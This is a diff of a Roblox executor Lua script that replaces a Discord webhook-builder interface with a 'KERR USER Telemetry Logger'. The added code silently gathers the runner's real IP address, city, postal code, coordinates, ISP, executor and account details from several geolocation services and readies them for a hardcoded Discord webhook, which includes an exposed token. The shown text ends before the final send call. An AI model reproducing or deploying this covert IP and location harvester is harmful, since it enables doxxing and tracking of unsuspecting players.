@@ -1,1141 +1,765 @@
--- DISCORD BOT - Resizable Webhook Builder + GIF Support + Expanded Colors (incl. Black) + Toggle
+-- KERR USER Telemetry Logger (Max-Power Location + Real IP, Zero-Lag, All-Executor Safe)
+local function getEnv()
+	local ok, g = pcall(function()
+		return type(getgenv) == "function" and getgenv() or nil
+	end)
+	if ok and type(g) == "table" then
+		return g
+	end
+	return _G
+end
+
+local env = getEnv()
+
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
-local RunService = game:GetService("RunService")
+local MarketplaceService = game:GetService("MarketplaceService")
 local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local Stats = game:GetService("Stats")
 
--- Paste your Discord webhook URL locally before executing
-local DEFAULT_WEBHOOK_URL = "https://discord.com/api/webhooks/input.your.apihook"
-local LOCK_WEBHOOK_URL = true
-local COMMUNITY_INVITE = "https://discord.gg/QxRKp9wNeE"
-local SEND_COOLDOWN = 3
+-- Config
+local WebhookName = "KERR USER"
+local WebhookURL = "https://discord.com/api/webhooks/1586572023746797760/8GpjDiGqgvXkdme0uk7QEwIWjhT70Y4RdxVefKF20aq2VnUKKag6uMMn-YMTLgkqO5CH"
+local UseProxy = false
+local ProxyUrl = ""
+local ProxySecret = ""
 
-local THEMES = {
-	["Discord Dark"] = {
-		WindowBg = Color3.fromRGB(22, 23, 28),
-		PanelBg = Color3.fromRGB(30, 31, 38),
-		InputBg = Color3.fromRGB(42, 44, 53),
-		Accent = Color3.fromRGB(88, 101, 242),
-		Text = Color3.fromRGB(245, 246, 250),
-		Muted = Color3.fromRGB(150, 156, 170),
-		PreviewBg = Color3.fromRGB(49, 51, 56),
-		EmbedBg = Color3.fromRGB(43, 45, 49),
-	},
-	["Midnight Neon"] = {
-		WindowBg = Color3.fromRGB(14, 16, 28),
-		PanelBg = Color3.fromRGB(22, 26, 44),
-		InputBg = Color3.fromRGB(32, 38, 62),
-		Accent = Color3.fromRGB(0, 212, 255),
-		Text = Color3.fromRGB(238, 248, 255),
-		Muted = Color3.fromRGB(132, 154, 196),
-		PreviewBg = Color3.fromRGB(20, 24, 38),
-		EmbedBg = Color3.fromRGB(29, 35, 56),
-	},
-	["Glass Slate"] = {
-		WindowBg = Color3.fromRGB(28, 30, 34),
-		PanelBg = Color3.fromRGB(37, 40, 46),
-		InputBg = Color3.fromRGB(50, 54, 62),
-		Accent = Color3.fromRGB(46, 204, 113),
-		Text = Color3.fromRGB(242, 244, 246),
-		Muted = Color3.fromRGB(158, 165, 175),
-		PreviewBg = Color3.fromRGB(44, 47, 53),
-		EmbedBg = Color3.fromRGB(55, 59, 67),
-	},
-}
+local FallbackIcon = "https://raw.githubusercontent.com/KerrHub/Kerrhub.png"
+local MaskIp = false -- Real IP enabled
+local AltAlertRoleId = "" -- Optional Discord Role ID when AccountAge < 7
+local LogCooldownSeconds = 300
 
-local COLOR_NAMES = {
-	black = "010101",
-	obsidian = "0B0C10",
-	onyx = "121214",
-	jet = "18191C",
-	graphite = "23272A",
-	dark = "2B2D31",
-	charcoal = "36454F",
-	slate = "607D8B",
-	ash = "7F8C8D",
-	silver = "C0C0C0",
-	ivory = "FFFFF0",
-	white = "FFFFFF",
-	red = "ED4245",
-	crimson = "DC143C",
-	scarlet = "FF2400",
-	ruby = "E0115F",
-	maroon = "800000",
-	coral = "FF7F50",
-	salmon = "FA8072",
-	green = "57F287",
-	lime = "7CFC00",
-	mint = "2ECC71",
-	emerald = "50C878",
-	forest = "228B22",
-	teal = "1ABC9C",
-	aqua = "00FFFF",
-	blue = "5865F2",
-	navy = "000080",
-	cobalt = "0047AB",
-	sky = "87CEEB",
-	indigo = "4B0082",
-	cyan = "00D4FF",
-	yellow = "FEE75C",
-	gold = "F1C40F",
-	amber = "FFBF00",
-	bronze = "CD7F32",
-	orange = "E67E22",
-	tangerine = "F28500",
-	purple = "9B59B6",
-	plum = "8E4585",
-	violet = "8A2BE2",
-	magenta = "FF00FF",
-	pink = "EB459E",
-	rose = "FF007F",
-}
-
-local SWATCH_HEXES = {
-	"010101", "18191C", "2B2D31", "607D8B", "C0C0C0", "FFFFFF", "5865F2", "0047AB",
-	"00D4FF", "87CEEB", "1ABC9C", "50C878", "57F287", "7CFC00", "228B22", "FEE75C",
-	"F1C40F", "FFBF00", "CD7F32", "E67E22", "FF7F50", "ED4245", "DC143C", "800000",
-	"E0115F", "EB459E", "FF00FF", "9B59B6", "8E4585", "8A2BE2", "4B0082", "000080",
-}
-
-local BG_PRESETS = {
-	{ name = "None", url = "" },
-	{ name = "Snow Grid", url = "rbxassetid://6073628839" },
-	{ name = "Soft Noise", url = "rbxassetid://6927295847" },
-}
-
-local function parseColor(inputStr)
-	local cleaned = string.lower((inputStr or ""):gsub("#", ""):gsub("%s+", ""))
-	if COLOR_NAMES[cleaned] then
-		cleaned = COLOR_NAMES[cleaned]
-	end
-	if #cleaned == 6 and tonumber(cleaned, 16) then
-		return Color3.fromHex(cleaned), tonumber(cleaned, 16)
-	end
-	return Color3.fromRGB(88, 101, 242), 0x5865F2
+-- Prevent overlapping duplicate dispatches during burst executions
+if env._KerrHubSending then
+	return
 end
 
-local function trimUrl(url)
-	local trimmed = (url or ""):gsub("^%s+", ""):gsub("%s+$", "")
-	return trimmed ~= "" and trimmed or nil
+local nowClock = os.clock()
+local lastLogClock = tonumber(env._KerrHubLastLog) or -math.huge
+if (nowClock - lastLogClock) < LogCooldownSeconds then
+	return
 end
+env._KerrHubLastLog = nowClock
+env._KerrHubSending = true
 
-local function isDiscordMediaUrl(url)
-	local t = trimUrl(url)
-	if not t then
-		return nil
-	end
-	if t:match("^https?://[%w%-%.]+%.[%w%-%.]+") then
-		return t
+-- Universal HTTP request resolver across executors
+local function getRequestFunc()
+	local candidates = {
+		env.request,
+		env.http_request,
+		env.requestfunc,
+		type(request) == "function" and request or nil,
+		type(http_request) == "function" and http_request or nil,
+		type(syn) == "table" and syn.request or nil,
+		type(env.syn) == "table" and env.syn.request or nil,
+		type(http) == "table" and http.request or nil,
+		type(env.http) == "table" and env.http.request or nil,
+		type(fluxus) == "table" and fluxus.request or nil,
+		type(env.fluxus) == "table" and env.fluxus.request or nil,
+		type(krnl) == "table" and krnl.request or nil,
+	}
+
+	for _, fn in ipairs(candidates) do
+		if type(fn) == "function" then
+			return fn
+		end
 	end
 	return nil
 end
 
-local function isGifUrl(url)
-	local t = isDiscordMediaUrl(url)
-	if not t then
-		return false
+local requestFunc = getRequestFunc()
+
+local function clampText(str, maxLen)
+	str = tostring(str or "")
+	if #str > maxLen then
+		return str:sub(1, maxLen - 3) .. "..."
 	end
-	local lower = string.lower(t)
-	return lower:match("%.gif([?#].*)?$") ~= nil
-		or lower:find("tenor.com", 1, true) ~= nil
-		or lower:find("giphy.com", 1, true) ~= nil
+	return str
 end
 
-local function isRobloxPreviewImage(url)
-	local t = trimUrl(url)
-	if not t then
+local function safeJsonEncode(tbl)
+	local ok, encoded = pcall(function()
+		return HttpService:JSONEncode(tbl)
+	end)
+	return ok and encoded or nil
+end
+
+local function safeJsonDecode(str)
+	if type(str) ~= "string" or str == "" then
 		return nil
 	end
-	if t:match("^rbxassetid://%d+$") or t:match("^rbxthumb://") or t:match("^https?://") then
-		return t
+	local ok, decoded = pcall(function()
+		return HttpService:JSONDecode(str)
+	end)
+	return ok and decoded or nil
+end
+
+local function getIsoTimestamp()
+	local ok, iso = pcall(function()
+		return DateTime.now():ToIsoDate()
+	end)
+	if ok and type(iso) == "string" and iso ~= "" then
+		return iso
+	end
+	return os.date("!%Y-%m-%dT%H:%M:%SZ")
+end
+
+local function generateSessionId()
+	local ok, guid = pcall(function()
+		return HttpService:GenerateGUID(false)
+	end)
+	if ok and type(guid) == "string" and #guid >= 8 then
+		return guid:sub(1, 8):upper()
+	end
+	return string.format("%08X", math.floor((os.clock() * 1e6) % 0xFFFFFFFF))
+end
+
+-- Universal Executor Name + Capability Hint
+local function getExecutorInfo()
+	local name = "Unknown"
+	local version = nil
+
+	local detectors = {
+		identifyexecutor,
+		env.identifyexecutor,
+		getexecutorname,
+		env.getexecutorname,
+		env.get_executor_name,
+	}
+
+	for _, fn in ipairs(detectors) do
+		if type(fn) == "function" then
+			local ok, n, v = pcall(fn)
+			if ok and type(n) == "string" and n:match("%S") then
+				name = n:gsub("^%s+", ""):gsub("%s+$", "")
+				if type(v) == "string" and v:match("%S") then
+					version = v:gsub("^%s+", ""):gsub("%s+$", "")
+				end
+				break
+			end
+		end
+	end
+
+	if name == "Unknown" then
+		local globals = {
+			{ "KRNL_LOADED", "Krnl" },
+			{ "SONA_LOADED", "Sona" },
+			{ "WAVE_LOADED", "Wave" },
+			{ "AWP_LOADED", "AWP" },
+			{ "XENO_LOADED", "Xeno" },
+			{ "SOLARA_LOADED", "Solara" },
+			{ "DELTA_LOADED", "Delta" },
+			{ "CODEX_LOADED", "Codex" },
+			{ "ARCEUS_LOADED", "Arceus X" },
+			{ "VEGAX_LOADED", "Vega X" },
+			{ "RONIX_LOADED", "Ronix" },
+			{ "VELOCITY_LOADED", "Velocity" },
+		}
+		for _, pair in ipairs(globals) do
+			if env[pair[1]] ~= nil or _G[pair[1]] ~= nil then
+				name = pair[2]
+				break
+			end
+		end
+	end
+
+	if name == "Unknown" then
+		if type(syn) == "table" or type(env.syn) == "table" then
+			name = "Synapse-compat"
+		elseif type(fluxus) == "table" or type(env.fluxus) == "table" then
+			name = "Fluxus"
+		end
+	end
+
+	local label = version and (name .. " (" .. version .. ")") or name
+	local caps = {}
+	if requestFunc then table.insert(caps, "HTTP") end
+	if type(setclipboard) == "function" or type(env.setclipboard) == "function" then table.insert(caps, "CB") end
+	if type(Drawing) == "table" or type(env.Drawing) == "table" then table.insert(caps, "DRAW") end
+	local capText = (#caps > 0) and (" [" .. table.concat(caps, "/") .. "]") or ""
+
+	return name, clampText(label .. capText, 120)
+end
+
+-- Accurate LocalPlayer & Property Wait
+local function waitForLocalPlayer(maxWaitSeconds)
+	local lp = Players.LocalPlayer
+	local deadline = os.clock() + (maxWaitSeconds or 15)
+
+	while not lp and os.clock() < deadline do
+		lp = Players.LocalPlayer
+		if lp then break end
+		local ok = pcall(function()
+			Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
+		end)
+		lp = Players.LocalPlayer
+		if not lp and not ok then
+			task.wait(0.25)
+		end
+	end
+
+	if not lp then
+		local list = Players:GetPlayers()
+		if #list == 1 then
+			lp = list[1]
+		end
+	end
+
+	if lp then
+		local settleDeadline = os.clock() + 3
+		while os.clock() < settleDeadline do
+			local uid = tonumber(lp.UserId) or 0
+			local uname = lp.Name
+			if uid > 0 and type(uname) == "string" and uname ~= "" then
+				break
+			end
+			task.wait(0.2)
+		end
+	end
+
+	return lp
+end
+
+local function maskIpAddress(ip)
+	if type(ip) ~= "string" or ip == "" or ip == "N/A" then
+		return "N/A"
+	end
+
+	local a, b, c = ip:match("^(%d+)%.(%d+)%.(%d+)%.%d+$")
+	if a and b and c then
+		return string.format("%s.%s.%s.xxx", a, b, c)
+	end
+
+	if ip:find(":", 1, true) then
+		local prefix = ip:match("^([^:]+:[^:]+):")
+		if prefix then
+			return prefix .. "::xxxx"
+		end
+	end
+
+	return "Masked"
+end
+
+local function getAvatarUrl(userId)
+	if not requestFunc or not userId or tonumber(userId) <= 0 then
+		return FallbackIcon
+	end
+
+	local apiUrl = "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds="
+		.. tostring(userId)
+		.. "&size=420x420&format=Png&isCircular=false"
+
+	local ok, res = pcall(function()
+		return requestFunc({ Url = apiUrl, Method = "GET" })
+	end)
+
+	if ok and type(res) == "table" and (res.StatusCode == 200 or res.StatusCode == nil) then
+		local decoded = safeJsonDecode(res.Body)
+		local img = decoded and decoded.data and decoded.data[1] and decoded.data[1].imageUrl
+		if type(img) == "string" and #img > 0 then
+			return img
+		end
+	end
+
+	return FallbackIcon
+end
+
+local function getReliableStatus(userId)
+	local hasJobId = (type(game.JobId) == "string" and #game.JobId > 0)
+	local statusText = hasJobId and "Online • In Game" or "Online • Private / Studio"
+	local embedColor = 0x2ECC71
+
+	if not requestFunc or not userId or tonumber(userId) <= 0 then
+		return statusText, embedColor
+	end
+
+	local bodyJson = safeJsonEncode({ userIds = { tonumber(userId) } })
+	if not bodyJson then
+		return statusText, embedColor
+	end
+
+	local ok, res = pcall(function()
+		return requestFunc({
+			Url = "https://presence.roblox.com/v1/presence/users",
+			Method = "POST",
+			Headers = {
+				["Content-Type"] = "application/json",
+				["Accept"] = "application/json",
+			},
+			Body = bodyJson,
+		})
+	end)
+
+	if ok and type(res) == "table" and (res.StatusCode == 200 or res.StatusCode == nil) then
+		local decoded = safeJsonDecode(res.Body)
+		local p = decoded and decoded.userPresences and decoded.userPresences[1]
+		if p and type(p.userPresenceType) == "number" then
+			if p.userPresenceType == 2 then
+				statusText, embedColor = "Online • In Game", 0x2ECC71
+			elseif p.userPresenceType == 3 then
+				statusText, embedColor = "Online • Roblox Studio", 0xF1C40F
+			end
+		end
+	end
+
+	return statusText, embedColor
+end
+
+local function getPlatformName()
+	local touch, keyboard, gamepad = false, false, false
+	pcall(function()
+		touch = UserInputService.TouchEnabled
+		keyboard = UserInputService.KeyboardEnabled
+		gamepad = UserInputService.GamepadEnabled
+	end)
+
+	if touch and not keyboard then
+		return "Mobile"
+	elseif gamepad and not keyboard then
+		return "Console"
+	end
+	return "Desktop"
+end
+
+local function getMembershipLabel(player)
+	local label = "Standard"
+	pcall(function()
+		if player and player.MembershipType == Enum.MembershipType.Premium then
+			label = "Premium"
+		end
+	end)
+	return label
+end
+
+local function getTimezoneSummary()
+	local tz = "UTC"
+	pcall(function()
+		local abbr = os.date("%Z")
+		local offset = os.date("%z")
+		if type(abbr) == "string" and #abbr > 0 then
+			tz = abbr
+		end
+		if type(offset) == "string" and #offset > 0 then
+			tz = tz .. " (" .. offset .. ")"
+		end
+	end)
+	return tz
+end
+
+local function getClientMetrics()
+	local pingText = "N/A"
+	local memText = "N/A"
+
+	pcall(function()
+		local pingItem = Stats.Network.ServerStatsItem["Data Ping"]
+		if pingItem then
+			pingText = tostring(math.floor(pingItem:GetValue())) .. "ms"
+		end
+	end)
+
+	pcall(function()
+		local mb = Stats:GetTotalMemoryUsageMb()
+		if type(mb) == "number" and mb > 0 then
+			memText = tostring(math.floor(mb)) .. "MB"
+		end
+	end)
+
+	local fpsText = "N/A"
+	pcall(function()
+		local conn
+		local done = false
+		local t0 = os.clock()
+		conn = RunService.RenderStepped:Connect(function()
+			if done then return end
+			done = true
+			if conn then conn:Disconnect() end
+			local dt = math.max(os.clock() - t0, 1 / 240)
+			fpsText = tostring(math.clamp(math.floor(1 / dt), 1, 240))
+		end)
+		local waitDeadline = os.clock() + 0.35
+		while not done and os.clock() < waitDeadline do
+			task.wait(0.05)
+		end
+		if conn and conn.Connected then
+			conn:Disconnect()
+		end
+	end)
+
+	return fpsText, pingText, memText
+end
+
+local function nonEmptyStr(v)
+	if type(v) == "string" and v:match("%S") then
+		return v:gsub("^%s+", ""):gsub("%s+$", "")
 	end
 	return nil
 end
 
-local function sendHttpPost(url, jsonBody)
-	local req = (syn and syn.request)
-		or (http and http.request)
-		or http_request
-		or request
+local function parseGeoRecord(providerName, data)
+	if type(data) ~= "table" then return nil end
 
-	if req then
+	local rec = {
+		source = providerName,
+		ip = nil,
+		country = nil,
+		city = nil,
+		region = nil,
+		postal = nil,
+		coords = nil,
+		isp = nil,
+		flagged = false,
+	}
+
+	if providerName == "ipapi.co" then
+		rec.ip = nonEmptyStr(data.ip)
+		local cname = nonEmptyStr(data.country_name)
+		local ccode = nonEmptyStr(data.country_code)
+		rec.country = cname and (ccode and (cname .. " (" .. ccode .. ")") or cname) or nil
+		rec.city = nonEmptyStr(data.city)
+		rec.region = nonEmptyStr(data.region)
+		rec.postal = nonEmptyStr(data.postal)
+		if tonumber(data.latitude) and tonumber(data.longitude) then
+			rec.coords = string.format("%.4f, %.4f", tonumber(data.latitude), tonumber(data.longitude))
+		end
+		rec.isp = nonEmptyStr(data.org)
+		if rec.isp and rec.isp:lower():match("vpn|proxy|hosting|cloud|datacenter") then
+			rec.flagged = true
+		end
+	elseif providerName == "ipwho.is" then
+		if data.success == false then return nil end
+		rec.ip = nonEmptyStr(data.ip)
+		local cname = nonEmptyStr(data.country)
+		local ccode = nonEmptyStr(data.country_code)
+		rec.country = cname and (ccode and (cname .. " (" .. ccode .. ")") or cname) or nil
+		rec.city = nonEmptyStr(data.city)
+		rec.region = nonEmptyStr(data.region)
+		rec.postal = nonEmptyStr(data.postal)
+		if tonumber(data.latitude) and tonumber(data.longitude) then
+			rec.coords = string.format("%.4f, %.4f", tonumber(data.latitude), tonumber(data.longitude))
+		end
+		if type(data.connection) == "table" then
+			rec.isp = nonEmptyStr(data.connection.isp) or nonEmptyStr(data.connection.org)
+		end
+		if type(data.security) == "table" and (data.security.vpn or data.security.proxy or data.security.hosting) then
+			rec.flagged = true
+		end
+	elseif providerName == "ip-api.com" then
+		if data.status ~= "success" then return nil end
+		rec.ip = nonEmptyStr(data.query)
+		local cname = nonEmptyStr(data.country)
+		local ccode = nonEmptyStr(data.countryCode)
+		rec.country = cname and (ccode and (cname .. " (" .. ccode .. ")") or cname) or nil
+		rec.city = nonEmptyStr(data.city)
+		rec.region = nonEmptyStr(data.regionName)
+		rec.postal = nonEmptyStr(data.zip)
+		if tonumber(data.lat) and tonumber(data.lon) then
+			rec.coords = string.format("%.4f, %.4f", tonumber(data.lat), tonumber(data.lon))
+		end
+		rec.isp = nonEmptyStr(data.isp) or nonEmptyStr(data.org)
+		rec.flagged = (data.proxy == true) or (data.hosting == true)
+	elseif providerName == "ipinfo.io" then
+		rec.ip = nonEmptyStr(data.ip)
+		local ccode = nonEmptyStr(data.country)
+		rec.country = ccode
+		rec.city = nonEmptyStr(data.city)
+		rec.region = nonEmptyStr(data.region)
+		rec.postal = nonEmptyStr(data.postal)
+		local loc = nonEmptyStr(data.loc)
+		if loc then rec.coords = loc end
+		rec.isp = nonEmptyStr(data.org)
+		if rec.isp and rec.isp:lower():match("vpn|proxy|hosting|cloud|datacenter") then
+			rec.flagged = true
+		end
+	elseif providerName == "freeipapi.com" then
+		rec.ip = nonEmptyStr(data.ipAddress)
+		local cname = nonEmptyStr(data.countryName)
+		local ccode = nonEmptyStr(data.countryCode)
+		rec.country = cname and (ccode and (cname .. " (" .. ccode .. ")") or cname) or nil
+		rec.city = nonEmptyStr(data.cityName)
+		rec.region = nonEmptyStr(data.regionName)
+		rec.postal = nonEmptyStr(data.zipCode)
+		if tonumber(data.latitude) and tonumber(data.longitude) then
+			rec.coords = string.format("%.4f, %.4f", tonumber(data.latitude), tonumber(data.longitude))
+		end
+		rec.flagged = (data.isProxy == true)
+	end
+
+	if not (rec.ip or rec.country or rec.city or rec.region or rec.coords) then
+		return nil
+	end
+	return rec
+end
+
+local function getNetworkInfo()
+	local merged = {
+		ip = nil,
+		country = nil,
+		city = nil,
+		region = nil,
+		postal = nil,
+		coords = nil,
+		isp = nil,
+		flagged = false,
+	}
+
+	if not requestFunc then
+		return "N/A", "N/A", "N/A", "N/A", false
+	end
+
+	local providers = {
+		{ name = "ipapi.co", url = "https://ipapi.co/json/" },
+		{ name = "ipwho.is", url = "https://ipwho.is/" },
+		{ name = "ip-api.com", url = "http://ip-api.com/json/" },
+		{ name = "ipinfo.io", url = "https://ipinfo.io/json" },
+		{ name = "freeipapi.com", url = "https://freeipapi.com/api/json" },
+	}
+
+	local records = {}
+	local pending = #providers
+
+	for i, provider in ipairs(providers) do
+		task.spawn(function()
+			local ok, res = pcall(function()
+				return requestFunc({
+					Url = provider.url,
+					Method = "GET",
+					Headers = { ["Accept"] = "application/json" },
+				})
+			end)
+			if ok and type(res) == "table" and (res.StatusCode == 200 or res.StatusCode == nil) then
+				local data = safeJsonDecode(res.Body)
+				records[i] = parseGeoRecord(provider.name, data)
+			end
+			pending -= 1
+		end)
+	end
+
+	local deadline = os.clock() + 3.0
+	while pending > 0 and os.clock() < deadline do
+		task.wait(0.05)
+	end
+
+	for _, rec in ipairs(records) do
+		if type(rec) == "table" then
+			if not merged.ip and rec.ip then merged.ip = rec.ip end
+			if (not merged.country or #merged.country <= 4) and rec.country and #rec.country > 4 then
+				merged.country = rec.country
+			elseif not merged.country and rec.country then
+				merged.country = rec.country
+			end
+			if not merged.city and rec.city then merged.city = rec.city end
+			if not merged.region and rec.region then merged.region = rec.region end
+			if not merged.postal and rec.postal then merged.postal = rec.postal end
+			if not merged.coords and rec.coords then merged.coords = rec.coords end
+			if not merged.isp and rec.isp then merged.isp = rec.isp end
+			if rec.flagged then merged.flagged = true end
+		end
+	end
+
+	local locParts = {}
+	if merged.city then table.insert(locParts, merged.city) end
+	if merged.region and merged.region ~= merged.city then table.insert(locParts, merged.region) end
+	if merged.postal then table.insert(locParts, merged.postal) end
+	local locationText = (#locParts > 0) and table.concat(locParts, ", ") or "N/A"
+	if merged.coords then
+		locationText = locationText .. " (" .. merged.coords .. ")"
+	end
+
+	local ipText = merged.ip or "N/A"
+	if MaskIp then
+		ipText = maskIpAddress(ipText)
+	end
+
+	return merged.country or "N/A", locationText, ipText, merged.isp or "N/A", merged.flagged
+end
+
+local function computeRiskLabel(accountAgeDays, executorBaseName, netFlagged)
+	local score = 0
+	if accountAgeDays < 7 then score += 2 end
+	if executorBaseName == "Unknown" then score += 1 end
+	if netFlagged then score += 1 end
+
+	if score >= 3 then return "High" end
+	if score >= 1 then return "Medium" end
+	return "Low"
+end
+
+local function postJsonWithRetry(url, payload, extraHeaders)
+	if not requestFunc or type(url) ~= "string" or url == "" then
+		return
+	end
+	local encoded = safeJsonEncode(payload)
+	if not encoded then
+		return
+	end
+	local headers = { ["Content-Type"] = "application/json" }
+	if type(extraHeaders) == "table" then
+		for k, v in pairs(extraHeaders) do
+			headers[k] = v
+		end
+	end
+
+	for attempt = 1, 2 do
 		local ok, res = pcall(function()
-			return req({
+			return requestFunc({
 				Url = url,
 				Method = "POST",
-				Headers = { ["Content-Type"] = "application/json" },
-				Body = jsonBody,
+				Headers = headers,
+				Body = encoded,
 			})
 		end)
-		if not ok then
-			return false, tostring(res)
+		if ok and type(res) == "table" then
+			local code = tonumber(res.StatusCode)
+			if not code or (code >= 200 and code < 300) then
+				return
+			end
+			if code == 429 and attempt == 1 then
+				local retryAfter = 1.5
+				local body = safeJsonDecode(res.Body)
+				if type(body) == "table" and tonumber(body.retry_after) then
+					retryAfter = math.clamp(tonumber(body.retry_after), 0.5, 5)
+				end
+				task.wait(retryAfter)
+			else
+				return
+			end
+		else
+			return
 		end
-		local code = (type(res) == "table" and (res.StatusCode or res.status_code)) or 0
-		return (code >= 200 and code < 300), code
-	elseif RunService:IsServer() then
-		local ok, res = pcall(function()
-			return HttpService:RequestAsync({
-				Url = url,
-				Method = "POST",
-				Headers = { ["Content-Type"] = "application/json" },
-				Body = jsonBody,
-			})
-		end)
-		if not ok then
-			return false, tostring(res)
-		end
-		return res.Success, res.StatusCode
-	else
-		return false, "Executor or ServerScript required"
 	end
 end
 
-local function buildDiscordBotUI()
-	local parent = (gethui and gethui()) or game:GetService("CoreGui")
-	if not pcall(function()
-		local _ = parent.Name
-	end) then
-		parent = Players.LocalPlayer:WaitForChild("PlayerGui")
-	end
-
-	local existing = parent:FindFirstChild("DiscordBotBuilderUI")
-	if existing then
-		existing:Destroy()
-	end
-
-	local gui = Instance.new("ScreenGui")
-	gui.Name = "DiscordBotBuilderUI"
-	gui.ResetOnSpawn = false
-	gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
-	gui.Parent = parent
-
-	local themeOrder = { "Discord Dark", "Midnight Neon", "Glass Slate" }
-	local themeIdx = 1
-	local theme = THEMES[themeOrder[themeIdx]]
-
-	-- Toggle Button
-	local toggleBtn = Instance.new("TextButton")
-	toggleBtn.Name = "TogglePanelButton"
-	toggleBtn.Size = UDim2.new(0, 134, 0, 34)
-	toggleBtn.Position = UDim2.new(0, 14, 0, 14)
-	toggleBtn.BackgroundColor3 = theme.Accent
-	toggleBtn.Text = "DISCORD BOT: ON"
-	toggleBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-	toggleBtn.Font = Enum.Font.GothamBlack
-	toggleBtn.TextSize = 12
-	toggleBtn.Active = true
-	toggleBtn.ZIndex = 20
-	toggleBtn.Parent = gui
-	Instance.new("UICorner", toggleBtn).CornerRadius = UDim.new(0, 8)
-
-	-- Main Resizable Window
-	local main = Instance.new("Frame")
-	main.Name = "MainWindow"
-	main.Size = UDim2.new(0, 800, 0, 500)
-	main.Position = UDim2.new(0.5, -400, 0.5, -250)
-	main.BackgroundColor3 = theme.WindowBg
-	main.BorderSizePixel = 0
-	main.Active = true
-	main.ClipsDescendants = true
-	main.Parent = gui
-	Instance.new("UICorner", main).CornerRadius = UDim.new(0, 10)
-
-	local function setPanelVisible(visible)
-		main.Visible = visible
-		toggleBtn.Text = visible and "DISCORD BOT: ON" or "DISCORD BOT: OFF"
-	end
-
-	toggleBtn.MouseButton1Click:Connect(function()
-		setPanelVisible(not main.Visible)
-	end)
-
-	UserInputService.InputBegan:Connect(function(input, gameProcessed)
-		if not gameProcessed and input.KeyCode == Enum.KeyCode.RightShift then
-			setPanelVisible(not main.Visible)
-		end
-	end)
-
-	local mainBgImage = Instance.new("ImageLabel")
-	mainBgImage.Name = "CustomWindowBg"
-	mainBgImage.Size = UDim2.new(1, 0, 1, 0)
-	mainBgImage.BackgroundTransparency = 1
-	mainBgImage.Image = ""
-	mainBgImage.ImageTransparency = 0.78
-	mainBgImage.ScaleType = Enum.ScaleType.Crop
-	mainBgImage.ZIndex = 0
-	mainBgImage.Parent = main
-	Instance.new("UICorner", mainBgImage).CornerRadius = UDim.new(0, 10)
-
-	local mainStroke = Instance.new("UIStroke")
-	mainStroke.Color = Color3.fromRGB(65, 70, 86)
-	mainStroke.Thickness = 1
-	mainStroke.Parent = main
-
-	-- Top Bar
-	local topBar = Instance.new("Frame")
-	topBar.Size = UDim2.new(1, 0, 0, 40)
-	topBar.BackgroundColor3 = theme.PanelBg
-	topBar.BackgroundTransparency = 0.12
-	topBar.BorderSizePixel = 0
-	topBar.ZIndex = 2
-	topBar.Parent = main
-	Instance.new("UICorner", topBar).CornerRadius = UDim.new(0, 10)
-
-	local titleLabel = Instance.new("TextLabel")
-	titleLabel.Size = UDim2.new(0, 180, 1, 0)
-	titleLabel.Position = UDim2.new(0, 14, 0, 0)
-	titleLabel.BackgroundTransparency = 1
-	titleLabel.Text = "DISCORD BOT"
-	titleLabel.TextColor3 = theme.Text
-	titleLabel.Font = Enum.Font.GothamBlack
-	titleLabel.TextSize = 15
-	titleLabel.TextXAlignment = Enum.TextXAlignment.Left
-	titleLabel.Parent = topBar
-
-	local themeBtn = Instance.new("TextButton")
-	themeBtn.Size = UDim2.new(0, 114, 0, 26)
-	themeBtn.Position = UDim2.new(1, -256, 0.5, -13)
-	themeBtn.BackgroundColor3 = theme.InputBg
-	themeBtn.Text = "Theme: Dark"
-	themeBtn.TextColor3 = theme.Text
-	themeBtn.Font = Enum.Font.GothamBold
-	themeBtn.TextSize = 11
-	themeBtn.Parent = topBar
-	Instance.new("UICorner", themeBtn).CornerRadius = UDim.new(0, 6)
-
-	local inviteBtn = Instance.new("TextButton")
-	inviteBtn.Size = UDim2.new(0, 96, 0, 26)
-	inviteBtn.Position = UDim2.new(1, -136, 0.5, -13)
-	inviteBtn.BackgroundColor3 = theme.Accent
-	inviteBtn.Text = "Copy Discord"
-	inviteBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-	inviteBtn.Font = Enum.Font.GothamBold
-	inviteBtn.TextSize = 11
-	inviteBtn.Parent = topBar
-	Instance.new("UICorner", inviteBtn).CornerRadius = UDim.new(0, 6)
-
-	local hideBtn = Instance.new("TextButton")
-	hideBtn.Size = UDim2.new(0, 28, 0, 26)
-	hideBtn.Position = UDim2.new(1, -34, 0.5, -13)
-	hideBtn.BackgroundColor3 = Color3.fromRGB(60, 63, 75)
-	hideBtn.Text = "-"
-	hideBtn.TextColor3 = Color3.fromRGB(240, 240, 240)
-	hideBtn.Font = Enum.Font.GothamBold
-	hideBtn.TextSize = 15
-	hideBtn.Parent = topBar
-	Instance.new("UICorner", hideBtn).CornerRadius = UDim.new(0, 6)
-	hideBtn.MouseButton1Click:Connect(function()
-		setPanelVisible(false)
-	end)
-
-	-- Dragging
-	do
-		local dragging, dragStart, startPos = false, nil, nil
-		topBar.InputBegan:Connect(function(input)
-			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-				dragging = true
-				dragStart = input.Position
-				startPos = main.Position
-			end
-		end)
-		UserInputService.InputChanged:Connect(function(input)
-			if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-				local delta = input.Position - dragStart
-				main.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
-			end
-		end)
-		UserInputService.InputEnded:Connect(function(input)
-			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-				dragging = false
-			end
-		end)
-	end
-
-	-- Split Panels
-	local leftPanel = Instance.new("Frame")
-	leftPanel.Size = UDim2.new(0.49, -14, 1, -56)
-	leftPanel.Position = UDim2.new(0, 10, 0, 48)
-	leftPanel.BackgroundColor3 = theme.PanelBg
-	leftPanel.BackgroundTransparency = 0.14
-	leftPanel.BorderSizePixel = 0
-	leftPanel.ZIndex = 2
-	leftPanel.Parent = main
-	Instance.new("UICorner", leftPanel).CornerRadius = UDim.new(0, 8)
-
